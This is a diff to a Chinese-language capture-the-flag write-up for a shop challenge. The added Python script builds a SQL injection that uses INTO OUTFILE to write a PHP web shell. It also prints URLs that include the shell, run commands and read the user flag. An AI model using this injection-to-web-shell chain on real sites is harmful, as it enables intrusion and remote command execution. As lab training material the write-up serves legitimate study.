@@ -38,13 +38,25 @@ Zipping Watches 是一个提供商品目录、商品详情、购物车、订单�
 ~~~python
 php = '<?php if(isset($_GET["cmd"])) system($_GET["cmd"]); ?>'
 payload_hex = php.encode().hex()
+import secrets
+from urllib.parse import urlencode
+
+path = "/dev/shm/zipping-" + secrets.token_hex(5) + ".php"
+sql = chr(10) + "100' UNION SELECT 0x" + payload_hex + ",2,3,4,5,6,7,8 INTO OUTFILE '" + path + "'-- -1"
+print("SQL URL: http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": "product", "id": sql}))
+print("Execution URL: http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": path[:-4], "cmd": "id"}))
+print("Flag URL: http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": path[:-4], "cmd": "cat /home/rektsu/user.txt"}))
 ~~~
 
-利用商品编号过滤器的换行边界，将 UNION 查询结果通过 MariaDB SELECT ... INTO OUTFILE 写入一个新的 PHP 文件，例如 `/dev/shm/zipping-<随机值>.php`。文件必须使用一个尚不存在的随机名称，避免 OUTFILE 因目标文件已存在而失败。
+将 sql 放入 id 参数，并保留开头的换行。该查询会通过 MariaDB SELECT ... INTO OUTFILE 写入一个新的 PHP 文件。文件必须使用一个尚不存在的随机名称，避免 OUTFILE 因目标文件已存在而失败。
 
-写入后，调用商城的页面加载入口，将 page 参数设置为不带 `.php` 后缀的文件路径，并传入 cmd=id。页面加载逻辑会补上 `.php` 后缀并包含该文件。确认响应中的执行身份为 www-data。
+接着调用商城的页面加载入口。page 参数使用不带 `.php` 后缀的文件路径，cmd 参数先设置为 id：
 
-最后将 cmd 设置为读取 `/home/rektsu/user.txt`，从响应中读取第三枚 Flag。执行权限止于普通 Web 服务账户，不需要 SSH 或 Linux Root。
+~~~text
+http://TARGET_IP:8080/shop/index.php?page=/dev/shm/zipping-<random>&cmd=id
+~~~
+
+页面加载逻辑会补上 `.php` 后缀并包含该文件。确认响应中的执行身份为 www-data。最后将 cmd 设置为 cat /home/rektsu/user.txt，从响应中读取第三枚 Flag。执行权限止于普通 Web 服务账户，不需要 SSH 或 Linux Root。
 
 ### 原理与漏洞根因
 
